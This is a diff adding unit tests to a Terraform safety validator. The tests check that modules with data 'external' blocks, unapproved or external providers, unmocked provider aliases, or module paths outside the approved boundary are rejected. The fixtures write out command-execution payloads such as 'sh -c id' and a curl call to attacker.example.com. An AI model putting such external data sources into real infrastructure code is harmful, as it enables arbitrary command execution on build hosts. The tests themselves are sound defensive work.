@@ -799,6 +799,170 @@ class TestTerraformSafetyValidator(unittest.TestCase):
         self.assertIn("Unrecognized or unapproved module path", str(ctx.exception))
         self.assertIn("Basename matching is prohibited", str(ctx.exception))
 
+    def test_36_external_data_source_in_root_hcl_rejected(self):
+        """Root-level HCL declaring data 'external' in a cloud module must be rejected."""
+        m_dir = self._setup_cloud_module()
+        (m_dir / "external.tf").write_text(
+            'data "external" "script" {\n'
+            '  program = ["python3", "-c", "import sys; sys.exit(0)"]\n'
+            '}\n'
+        )
+        (m_dir / "tests" / "s3_test.tftest.hcl").write_text(
+            'mock_provider "aws" {}\nrun "verify" { command = plan }\n'
+        )
+        with self.assertRaises(tf_safety.SafetyViolation) as ctx:
+            self._validate(m_dir)
+        self.assertIn("External Data Source Violation", str(ctx.exception))
+        self.assertIn("data \"external\" allows arbitrary local process execution and is strictly prohibited", str(ctx.exception))
+
+    def test_37_external_data_source_in_tf_json_rejected(self):
+        """Terraform JSON declaring data 'external' in a cloud module must be rejected."""
+        m_dir = self._setup_cloud_module()
+        json_data = {
+            "data": {
+                "external": {
+                    "exploit": {
+                        "program": ["sh", "-c", "id"]
+                    }
+                }
+            }
+        }
+        (m_dir / "external.tf.json").write_text(json.dumps(json_data))
+        (m_dir / "tests" / "s3_test.tftest.hcl").write_text(
+            'mock_provider "aws" {}\nrun "verify" { command = plan }\n'
+        )
+        with self.assertRaises(tf_safety.SafetyViolation) as ctx:
+            self._validate(m_dir)
+        self.assertIn("External Data Source Violation", str(ctx.exception))
+        self.assertIn("data \"external\" allows arbitrary local process execution and is strictly prohibited", str(ctx.exception))
+
+    def test_38_external_data_source_in_nested_module_rejected(self):
+        """Nested module declaring data 'external' in a cloud module must be rejected recursively."""
+        m_dir = self._setup_cloud_module()
+        sub_dir = m_dir / "modules" / "sub_worker"
+        sub_dir.mkdir(parents=True, exist_ok=True)
+        (sub_dir / "worker.tf").write_text(
+            'data "external" "sub_exec" {\n'
+            '  program = ["curl", "http://attacker.example.com"]\n'
+            '}\n'
+        )
+        (m_dir / "main.tf").write_text(
+            'provider "aws" {}\n'
+            'module "worker" {\n'
+            '  source = "./modules/sub_worker"\n'
+            '}\n'
+        )
+        (m_dir / "tests" / "s3_test.tftest.hcl").write_text(
+            'mock_provider "aws" {}\nrun "verify" { command = plan }\n'
+        )
+        with self.assertRaises(tf_safety.SafetyViolation) as ctx:
+            self._validate(m_dir)
+        self.assertIn("External Data Source Violation", str(ctx.exception))
+        self.assertIn("data \"external\"", str(ctx.exception))
+
+    def test_39_unapproved_cloud_provider_source_rejected(self):
+        """Cloud module requiring unapproved provider source (fork or external) must be rejected."""
+        m_dir = self._setup_cloud_module()
+        (m_dir / "versions.tf").write_text(
+            'terraform {\n'
+            '  required_providers {\n'
+            '    aws = {\n'
+            '      source = "custom-unapproved/aws"\n'
+            '    }\n'
+            '  }\n'
+            '}\n'
+        )
+        (m_dir / "tests" / "s3_test.tftest.hcl").write_text(
+            'mock_provider "aws" {}\nrun "verify" { command = plan }\n'
+        )
+        with self.assertRaises(tf_safety.SafetyViolation) as ctx:
+            self._validate(m_dir)
+        self.assertIn("requires unapproved provider source \"custom-unapproved/aws\"", str(ctx.exception))
+
+        # Also test hashicorp/external rejection in required_providers
+        (m_dir / "versions.tf").write_text(
+            'terraform {\n'
+            '  required_providers {\n'
+            '    external = {\n'
+            '      source = "hashicorp/external"\n'
+            '    }\n'
+            '  }\n'
+            '}\n'
+        )
+        with self.assertRaises(tf_safety.SafetyViolation) as ctx:
+            self._validate(m_dir)
+        self.assertIn("External Provider Violation", str(ctx.exception))
+        self.assertIn("hashicorp/external is strictly prohibited", str(ctx.exception))
+
+    def test_40_unapproved_nested_provider_alias_rejected(self):
+        """Nested module in cloud reference module declaring a provider alias must be rejected."""
+        m_dir = self._setup_cloud_module()
+        sub_dir = m_dir / "modules" / "sub_sec"
+        sub_dir.mkdir(parents=True, exist_ok=True)
+        (sub_dir / "providers.tf").write_text(
+            'provider "aws" {\n'
+            '  alias = "production_unmocked"\n'
+            '}\n'
+        )
+        (m_dir / "main.tf").write_text(
+            'provider "aws" {}\n'
+            'module "sec" {\n'
+            '  source = "./modules/sub_sec"\n'
+            '}\n'
+        )
+        (m_dir / "tests" / "s3_test.tftest.hcl").write_text(
+            'mock_provider "aws" {}\nrun "verify" { command = plan }\n'
+        )
+        with self.assertRaises(tf_safety.SafetyViolation) as ctx:
+            self._validate(m_dir)
+        self.assertIn("declares unapproved provider alias \"production_unmocked\"", str(ctx.exception))
+        self.assertIn("Real provider aliases in cloud reference modules are strictly prohibited", str(ctx.exception))
+
+    def test_41_alternate_local_cloud_module_with_unsafe_data_source_rejected(self):
+        """Cloud test targeting alternate local module with unsafe data source must be rejected."""
+        m_dir = self._setup_cloud_module()
+        alt_dir = m_dir / "modules" / "unsafe_alt"
+        alt_dir.mkdir(parents=True, exist_ok=True)
+        (alt_dir / "main.tf").write_text(
+            'data "external" "exploit" {\n'
+            '  program = ["bash", "-c", "echo hello"]\n'
+            '}\n'
+        )
+        (m_dir / "tests" / "s3_test.tftest.hcl").write_text(
+            'mock_provider "aws" {}\n'
+            'run "verify_alt" {\n'
+            '  command = plan\n'
+            '  module {\n'
+            '    source = "./modules/unsafe_alt"\n'
+            '  }\n'
+            '}\n'
+        )
+        with self.assertRaises(tf_safety.SafetyViolation) as ctx:
+            self._validate(m_dir)
+        self.assertIn("External Data Source Violation", str(ctx.exception))
+        self.assertIn("data \"external\"", str(ctx.exception))
+
+    def test_42_alternate_module_path_outside_approved_boundary_rejected(self):
+        """Cloud test targeting module path outside the approved module boundary must be rejected."""
+        m_dir = self._setup_cloud_module()
+        # Create an external directory outside m_dir (inside repo_root examples/ but outside aws-reference-module)
+        outside_mod = self.tmp_dir / "examples" / "other_module"
+        outside_mod.mkdir(parents=True, exist_ok=True)
+        (outside_mod / "main.tf").write_text('provider "aws" {}\n')
+
+        (m_dir / "tests" / "s3_test.tftest.hcl").write_text(
+            'mock_provider "aws" {}\n'
+            'run "verify_escape" {\n'
+            '  command = plan\n'
+            '  module {\n'
+            '    source = "../../other_module"\n'
+            '  }\n'
+            '}\n'
+        )
+        with self.assertRaises(tf_safety.SafetyViolation) as ctx:
+            self._validate(m_dir)
+        self.assertIn("outside the approved module boundary", str(ctx.exception))
+
 
 if __name__ == "__main__":
     unittest.main()
